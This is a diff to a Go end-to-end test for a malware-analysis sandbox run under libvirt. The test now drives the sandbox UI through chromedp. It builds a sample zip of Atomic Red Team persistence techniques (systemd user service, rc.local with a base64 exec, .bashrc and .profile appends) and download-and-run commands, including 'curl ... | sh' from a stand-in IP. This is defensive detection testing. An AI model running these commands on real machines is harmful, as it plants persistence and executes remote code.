@@ -5,16 +5,19 @@
 // through the real capture firewall, DNS recorder and MITM proxy to the
 // internet. The guest is Debian 13 in the VM Cherry itself defines.
 //
-// The analyst's steps, all through the UI API and the Screen tab:
-//  1. Create VM (/api/setup) with a cloud-init seed as the "installer ISO".
+// The analyst's steps, each a click or keystroke in the real UI (chromedp),
+// paced for a watcher when headful (CHERRY_E2E_HEADFUL=1, CHERRY_E2E_PACE):
+//  1. Create VM with a cloud-init seed as the "installer ISO".
 //  2. The test swaps Cherry's blank disk for Debian's generic cloud image:
 //     the one step a person does by hand (installing the OS from the ISO).
-//  3. Start VM for install (/api/install); cloud-init runs the install
+//  3. Start VM for install; cloud-init runs the install
 //     command the UI shows, as the image's user. Wait for the agent.
-//  4. Log in on the VM screen (Screen tab), Save snapshot (/api/finish).
-//  5. Run a sample (/api/run reverts the snapshot), start it by typing into
-//     the Screen tab; process, autostart, file, connection, DNS, HTTP and
-//     decrypted HTTPS cards must come back, and libvirt screenshots.
+//  4. Log in on the VM screen (Screen tab), Save snapshot.
+//  5. Run sample (reverts the snapshot), start it by typing into the Screen
+//     tab. The sample runs Atomic Red Team tests (see atomics below);
+//     process, persistence, file, connection, DNS, HTTP and decrypted HTTPS
+//     cards must come back, and libvirt screenshots. Then the Activity and
+//     Process tree tabs, and Stop VM.
 //
 // Opt-in, and it changes this machine while it runs (CHERRY_LIBVIRT_E2E=1,
 // `just e2e-libvirt`). Needs: libvirtd with this user allowed on
@@ -31,8 +34,6 @@ import (
 	"encoding/json"
 	"fmt"
 	"image/png"
-	"io"
-	"mime/multipart"
 	"net/http"
 	"os"
 	"os/exec"
@@ -166,19 +167,42 @@ func TestRealCherryOnLibvirtEndToEnd(t *testing.T) {
 		}
 		return err == nil && r.StatusCode == 200
 	}, diag)
-	postJSON := func(path, body string) string {
-		t.Helper()
-		r, err := http.Post(lvUI+path, "application/json", strings.NewReader(body))
-		if err != nil {
-			t.Fatalf("%s: %v", path, err)
-		}
-		defer r.Body.Close()
-		b, _ := io.ReadAll(r.Body)
-		if r.StatusCode != 200 {
-			t.Fatalf("%s: %d %s\n%s", path, r.StatusCode, b, diag())
-		}
-		return string(b)
+	// ---- the analyst's browser: every step below is a click in the UI ----
+	actx, acancel := chromedp.NewExecAllocator(t.Context(), browserOpts(t, browser)...)
+	defer acancel()
+	bctx, bcancel := chromedp.NewContext(actx, chromedp.WithLogf(t.Logf))
+	defer bcancel()
+	// pace: the pause after each UI step, so a person watching a headful run
+	// (CHERRY_E2E_HEADFUL=1) can follow it; CHERRY_E2E_PACE=<ms> overrides.
+	var pace time.Duration
+	if os.Getenv("CHERRY_E2E_HEADFUL") != "" {
+		pace = 1500 * time.Millisecond
 	}
+	if ms, err := strconv.Atoi(os.Getenv("CHERRY_E2E_PACE")); err == nil {
+		pace = time.Duration(ms) * time.Millisecond
+	}
+	out := func() string {
+		s, _ := chromedp.Run(bctx, chromedp.Text(chromedp.ID("out")))
+		return s
+	}
+	ui := func(what string, actions ...chromedp.Action[chromedp.Void]) {
+		t.Helper()
+		t.Log("UI: " + what)
+		if err := chromedp.Do(bctx, actions...); err != nil {
+			t.Fatalf("UI: %s: %v\nOutput box: %s\n%s", what, err, out(), diag())
+		}
+		time.Sleep(pace)
+	}
+	// outHas waits for the Run tab's Output box to say something.
+	outHas := func(text string, d time.Duration) chromedp.Action[chromedp.Void] {
+		js, _ := json.Marshal(text)
+		return chromedp.Poll[chromedp.Void](`document.getElementById("out").textContent.includes(`+string(js)+`)`,
+			chromedp.WithPollingInterval(250*time.Millisecond), chromedp.WithPollingTimeout(d))
+	}
+	tab := func(name string) chromedp.Action[chromedp.Void] {
+		return chromedp.Click(chromedp.CSS(`[data-tab="` + name + `"]`))
+	}
+	ui("open Cherry", chromedp.Navigate(lvUI))
 
 	// ---- 1. Create VM, with the cloud-init seed as the installer ISO ----
 	install := vm.InstallCommand(lvOS, lvHostIP)
@@ -192,7 +216,9 @@ func TestRealCherryOnLibvirtEndToEnd(t *testing.T) {
 	if out, err := exec.Command("xorriso", "-as", "mkisofs", "-quiet", "-o", seedISO, "-V", "cidata", "-J", "-r", seedDir).CombinedOutput(); err != nil {
 		t.Fatalf("xorriso: %v\n%s", err, out)
 	}
-	t.Log("setup: " + postJSON("/api/setup", `{"os":"`+lvOS+`","iso":"`+seedISO+`","ip":"`+lvHostIP+`"}`))
+	ui("Run tab: pick the guest system", tab("run"), chromedp.SetValue(chromedp.ID("os"), lvOS))
+	ui("Prepare the VM: enter the ISO and host IP", chromedp.SetValue(chromedp.ID("iso"), seedISO), chromedp.SetValue(chromedp.ID("ip"), lvHostIP))
+	ui("click Create VM", chromedp.Click(chromedp.ID("b-setup")), outHas("install the OS manually", 2*time.Minute))
 
 	// The VM's machine type, as libvirt resolved and stored Cherry's 'q35':
 	// a concrete pc-q35-X.Y this QEMU does not call deprecated.
@@ -225,9 +251,9 @@ func TestRealCherryOnLibvirtEndToEnd(t *testing.T) {
 	var info struct {
 		VirtualSize int64 `json:"virtual-size"`
 	}
-	out, err := exec.Command("qemu-img", "info", "--output=json", disk).Output()
-	if err != nil || json.Unmarshal(out, &info) != nil || info.VirtualSize == 0 {
-		t.Fatalf("qemu-img info %s: %v %s", disk, err, out)
+	infoJSON, err := exec.Command("qemu-img", "info", "--output=json", disk).Output()
+	if err != nil || json.Unmarshal(infoJSON, &info) != nil || info.VirtualSize == 0 {
+		t.Fatalf("qemu-img info %s: %v %s", disk, err, infoJSON)
 	}
 	img := cachedImage(t, genericImageName, genericImageSHA512)
 	tmp := disk + ".new"
@@ -244,7 +270,7 @@ func TestRealCherryOnLibvirtEndToEnd(t *testing.T) {
 	}
 
 	// ---- 3. Start VM for install; cloud-init runs the shown command ----
-	t.Log("install: " + postJSON("/api/install", `{"os":"`+lvOS+`"}`))
+	ui("click Start VM for install", chromedp.Click(chromedp.ID("b-install")), outHas("The VM is starting", 2*time.Minute))
 	var state struct {
 		Running  bool       `json:"running"`
 		Session  string     `json:"session"`
@@ -261,10 +287,6 @@ func TestRealCherryOnLibvirtEndToEnd(t *testing.T) {
 	waitForLong(t, 8*time.Minute, "the installed agent to reach Cherry", func() bool { getState(); return state.LastSeen != nil }, diag)
 
 	// ---- 4. Log in on the VM screen, then Save snapshot ----
-	actx, acancel := chromedp.NewExecAllocator(t.Context(), browserOpts(t, browser)...)
-	defer acancel()
-	bctx, bcancel := chromedp.NewContext(actx, chromedp.WithLogf(t.Logf))
-	defer bcancel()
 	artifacts := os.Getenv("CHERRY_E2E_ARTIFACTS")
 	shot := func(name string) {
 		if artifacts == "" {
@@ -276,18 +298,19 @@ func TestRealCherryOnLibvirtEndToEnd(t *testing.T) {
 		}
 	}
 	connected := `document.getElementById("vnc-status").textContent === "Connected: QEMU (` + domain + `)"`
+	// screen opens the Screen tab and connects (again, after a revert
+	// restarted the VM's display).
 	screen := func() {
 		t.Helper()
-		if err := chromedp.Do(bctx, chromedp.Navigate(lvUI), chromedp.Click(chromedp.CSS(`[data-tab="screen"]`)),
-			chromedp.Poll[chromedp.Void](connected, chromedp.WithPollingTimeout(30*time.Second))); err != nil {
-			t.Fatalf("Screen tab: %v\n%s", err, diag())
+		ui("Screen tab", tab("screen"))
+		if ok, _ := chromedp.Run(bctx, chromedp.Evaluate[bool](connected)); !ok {
+			ui("click Connect", chromedp.Evaluate[chromedp.Void](`vnc.ws || document.getElementById("vnc-connect").click()`),
+				chromedp.Poll[chromedp.Void](connected, chromedp.WithPollingTimeout(30*time.Second)))
 		}
 	}
 	typeLine := func(s string, settle time.Duration) {
 		t.Helper()
-		if err := chromedp.Do(bctx, chromedp.SendKeys(chromedp.ID("vnc"), s+"\r")); err != nil {
-			t.Fatalf("type %q: %v", s, err)
-		}
+		ui("type on the VM screen: "+s, chromedp.SendKeys(chromedp.ID("vnc"), s+"\r"))
 		time.Sleep(settle)
 	}
 	screen()
@@ -295,9 +318,61 @@ func TestRealCherryOnLibvirtEndToEnd(t *testing.T) {
 	typeLine(vmUser, 2*time.Second)
 	typeLine(vmPassword, 5*time.Second)
 	shot("libvirt-1-logged-in")
-	postJSON("/api/finish", `{"os":"`+lvOS+`"}`)
+	ui("Run tab: click Save snapshot", tab("run"), chromedp.Click(chromedp.ID("b-finish")), outHas("snapshot taken", 5*time.Minute))
 
 	// ---- 5. Run a sample ----
+	// The sample emulates real attacker techniques with Atomic Red Team
+	// (https://github.com/redcanaryco/atomic-red-team): each test's own command
+	// with its default arguments (T1543.002's script path is where the zip
+	// extracts it); T1037.004 escalates with sudo, as the cloud user may.
+	// T1105's download is pinned to a commit so the run fetches a known script.
+	const atomics = `# T1543.002 a29738b0-0e14-488c-984f-6a851fcdbcfe: TeamPCP Aqua Trivy Persistence
+mkdir -p $HOME/.config/systemd/user
+cp "$HOME/Desktop/temp/sysmon.py" "$HOME/.config/systemd/user/sysmon.py"
+echo "[Unit]" > $HOME/.config/systemd/user/sysmon.service
+echo "Description=System Monitor Service" >> $HOME/.config/systemd/user/sysmon.service
+echo "" >> $HOME/.config/systemd/user/sysmon.service
+echo "[Service]" >> $HOME/.config/systemd/user/sysmon.service
+echo "Type=simple" >> $HOME/.config/systemd/user/sysmon.service
+echo "ExecStart=/usr/bin/python3 $HOME/.config/systemd/user/sysmon.py \"/tmp/pglog\"" >> $HOME/.config/systemd/user/sysmon.service
+echo "Restart=always" >> $HOME/.config/systemd/user/sysmon.service
+echo "" >> $HOME/.config/systemd/user/sysmon.service
+echo "[Install]" >> $HOME/.config/systemd/user/sysmon.service
+echo "WantedBy=default.target" >> $HOME/.config/systemd/user/sysmon.service
+systemctl --user daemon-reload
+systemctl --user enable sysmon.service
+systemctl --user start sysmon.service
+loginctl enable-linger $USER
+# T1037.004 126f71af-e1c9-405c-94ef-26a47b16c102: rc.local (the cloud user sudoes without a password)
+filename='/etc/rc.local';if [ ! -f $filename ];then sudo touch $filename;else sudo cp $filename /etc/rc.local.original;fi
+[ "$(uname)" = 'FreeBSD' ] && alias python3=python3.9 && printf '#\!/usr/local/bin/bash' | sudo tee /etc/rc.local || printf '#!/bin/bash' | sudo tee /etc/rc.local
+echo "\npython3 -c \"import os, base64;exec(base64.b64decode('aW1wb3J0IG9zCm9zLnBvcGVuKCdlY2hvIGF0b21pYyB0ZXN0IGZvciBtb2RpZnlpbmcgcmMubG9jYWwgPiAvdG1wL1QxMDM3LjAwNC5yYy5sb2NhbCcpCgo='))\"" | sudo tee -a /etc/rc.local
+printf 'exit 0' | sudo tee -a /etc/rc.local
+sudo chmod +x /etc/rc.local
+# T1546.004 0a898315-4cfa-4007-bafe-33a4646d115f: Add command to .bashrc
+echo 'echo "Hello from Atomic Red Team T1546.004" > /tmp/T1546.004' >> ~/.bashrc
+# T1546.004 bbdb06bc-bab6-4f5b-8232-ba3fbed51d77: Append commands user shell profile
+echo '# Atomic Red Team was here... T1546.004' >> ~/.profile
+# T1105 bdc373c5-e9cf-4563-8a7b-a9ba720a90f3: Linux Download File and Run
+curl -sO https://raw.githubusercontent.com/redcanaryco/atomic-red-team/1edbe50b8f49560110e6cf85161c1ef75a5732b7/atomics/T1105/src/atomic.sh; chmod +x atomic.sh | bash atomic.sh
+`
+	// atomics/T1543.002/src/sysmon.py at the same commit, the TeamPCP dropper's
+	// stand-in: writes a second stage to its argument and runs it detached.
+	const sysmonPy = `#!/usr/bin/env python3
+import os
+import subprocess
+import sys
+
+pglog_path = sys.argv[1] if len(sys.argv) > 1 else "/tmp/pglog"
+pglog_dir = os.path.dirname(pglog_path)
+if pglog_dir:
+    os.makedirs(pglog_dir, exist_ok=True)
+
+with open(pglog_path, "w") as f:
+    f.write("#!/bin/sh\n")
+os.chmod(pglog_path, 0o755)
+subprocess.Popen([pglog_path], start_new_session=True)
+`
 	marker := "cherrye2e" + strconv.Itoa(int(time.Now().Unix()%100000))
 	autostart := "/home/" + vmUser + "/.config/autostart/updater.desktop"
 	desktopEntry := "[Desktop Entry]\nType=Application\nName=updater\nExec=/bin/sh -c 'curl -s http://203.0.113.7/x | sh'\n"
@@ -308,23 +383,23 @@ func TestRealCherryOnLibvirtEndToEnd(t *testing.T) {
 		"    except Exception as e: print(u, e)\n" +
 		"s = socket.create_connection(('example.com', 80))\n" +
 		"time.sleep(600)\n"
-	script := "#!/bin/sh\nmkdir -p \"$HOME/.config/autostart\"\n" +
+	script := "#!/bin/sh\ncd \"$HOME\"\n" + atomics + "mkdir -p \"$HOME/.config/autostart\"\n" +
 		"printf '%s' \"" + desktopEntry + "\" > \"$HOME/.config/autostart/updater.desktop\"\n" +
 		"exec python3 - \"$1\" <<'EOF'\n" + py + "EOF\n"
 	var zb bytes.Buffer
 	zw := zip.NewWriter(&zb)
 	w, _ := zw.Create("dropper.sh")
 	w.Write([]byte(script))
+	w, _ = zw.Create("sysmon.py")
+	w.Write([]byte(sysmonPy))
 	zw.Close()
-	var mp bytes.Buffer
-	mw := multipart.NewWriter(&mp)
-	mw.WriteField("os", lvOS)
-	mw.WriteField("duration", "0")
-	fw, _ := mw.CreateFormFile("sample", "sample.zip")
-	fw.Write(zb.Bytes())
-	mw.Close()
-	var run struct{ Session string }
-	decode(t, must(http.Post(lvUI+"/api/run", mw.FormDataContentType(), &mp)), &run)
+	samplePath := filepath.Join(root, "sample.zip")
+	os.WriteFile(samplePath, zb.Bytes(), 0o644)
+	ui("Run a sample: no time limit, choose sample.zip", chromedp.SetValue(chromedp.ID("duration"), "0"),
+		chromedp.SetUploadFiles(chromedp.ID("sample"), []string{samplePath}))
+	ui("click Run sample", chromedp.Click(chromedp.ID("b-run")), outHas("Running sample.zip", 3*time.Minute))
+	getState()
+	run := struct{ Session string }{state.Session}
 	if run.Session == "" {
 		t.Fatalf("no session\n%s", diag())
 	}
@@ -381,6 +456,31 @@ func TestRealCherryOnLibvirtEndToEnd(t *testing.T) {
 		"HTTP request": func() bool {
 			return has(v.HTTP, func(c analysis.Card) bool { return strings.Contains(c.Summary, "http://example.com/cherry-http") }) != nil
 		},
+		"T1543.002 user service": func() bool {
+			return has(v.Reg, func(c analysis.Card) bool {
+				return field(c, "File") == "/home/"+vmUser+"/.config/systemd/user/sysmon.service"
+			}) != nil
+		},
+		"T1543.002 second stage /tmp/pglog": func() bool {
+			return has(v.File, func(c analysis.Card) bool { return field(c, "Path") == "/tmp/pglog" && c.Download != "" }) != nil
+		},
+		"T1037.004 rc.local": func() bool {
+			return has(v.Reg, func(c analysis.Card) bool { return field(c, "File") == "/etc/rc.local" }) != nil
+		},
+		"T1546.004 .bashrc": func() bool {
+			return has(v.Reg, func(c analysis.Card) bool { return field(c, "File") == "/home/"+vmUser+"/.bashrc" }) != nil
+		},
+		"T1546.004 .profile": func() bool {
+			return has(v.Reg, func(c analysis.Card) bool { return field(c, "File") == "/home/"+vmUser+"/.profile" }) != nil
+		},
+		"T1105 download (HTTPS)": func() bool {
+			return has(v.HTTP, func(c analysis.Card) bool { return strings.Contains(c.Summary, "raw.githubusercontent.com") }) != nil
+		},
+		"T1105 dropped atomic.sh": func() bool {
+			return has(v.File, func(c analysis.Card) bool {
+				return field(c, "Path") == "/home/"+vmUser+"/atomic.sh" && c.Download != ""
+			}) != nil
+		},
 		"HTTPS request": func() bool {
 			return has(v.HTTP, func(c analysis.Card) bool { return strings.Contains(c.Summary, "https://example.com/cherry-https") }) != nil
 		},
@@ -411,5 +511,9 @@ func TestRealCherryOnLibvirtEndToEnd(t *testing.T) {
 	shot("libvirt-3-done")
 	t.Logf("real Cherry on libvirt: %d process, %d autostart, %d file, %d connection, %d DNS, %d HTTP cards; verdict %s",
 		len(v.Proc), len(v.Reg), len(v.File), len(v.Net), len(v.DNS), len(v.HTTP), v.Verdict.Level)
-	postJSON("/api/stop", `{"os":"`+lvOS+`"}`)
+	ui("Activity tab: the cards", tab("activity"))
+	time.Sleep(3 * pace)
+	ui("Process tree tab", tab("tree"))
+	time.Sleep(pace)
+	ui("Run tab: click Stop VM", tab("run"), chromedp.Click(chromedp.ID("b-stop")), outHas("Stopping VM for", time.Minute))
 }
